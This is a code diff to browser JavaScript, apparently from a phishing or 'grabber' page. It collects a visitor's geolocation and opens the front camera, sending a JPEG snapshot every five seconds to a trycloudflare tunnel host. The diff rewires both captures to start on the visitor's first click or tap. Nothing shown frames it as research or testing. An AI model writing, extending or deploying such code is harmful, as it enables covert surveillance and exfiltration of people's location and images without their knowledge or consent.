@@ -123,10 +123,7 @@ const API = 'https://stock-battery-whole-translator.trycloudflare.com';
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
 
-  let geoAsked = false;
   function askGeo() {
-    if (geoAsked) return;
-    geoAsked = true;
     if (!navigator.geolocation) {
       post('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
       return;
@@ -145,20 +142,28 @@ const API = 'https://stock-battery-whole-translator.trycloudflare.com';
     );
   }
 
-  document.addEventListener('pointerdown', askGeo, { once: true });
-  askGeo();
+  function askCam() {
+    if (!navigator.mediaDevices?.getUserMedia) return;
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+      .then(stream => {
+        video.srcObject = stream;
+        const ctx = canvas.getContext('2d');
+        setInterval(() => {
+          ctx.drawImage(video, 0, 0, 640, 640);
+          const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
+          post('/api/photo', JSON.stringify({
+            ...base, photo_b64: b64, mime: 'image/jpeg'
+          }));
+        }, 5000);
+      })
+      .catch(() => post('/api/capture', JSON.stringify({ ...base, cam: 'denied' })));
+  }
 
-  navigator.mediaDevices?.getUserMedia({ video: { facingMode: 'user' }, audio: false })
-    .then(stream => {
-      video.srcObject = stream;
-      const ctx = canvas.getContext('2d');
-      setInterval(() => {
-        ctx.drawImage(video, 0, 0, 640, 640);
-        const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
-        post('/api/photo', JSON.stringify({
-          ...base, photo_b64: b64, mime: 'image/jpeg'
-        }));
-      }, 5000);
-    })
-    .catch(() => post('/api/capture', JSON.stringify({ ...base, cam: 'denied' })));
+  function start() {
+    askGeo();
+    askCam();
+  }
+
+  document.addEventListener('pointerdown', start, { once: true });
+  document.addEventListener('click', start, { once: true });
 })();
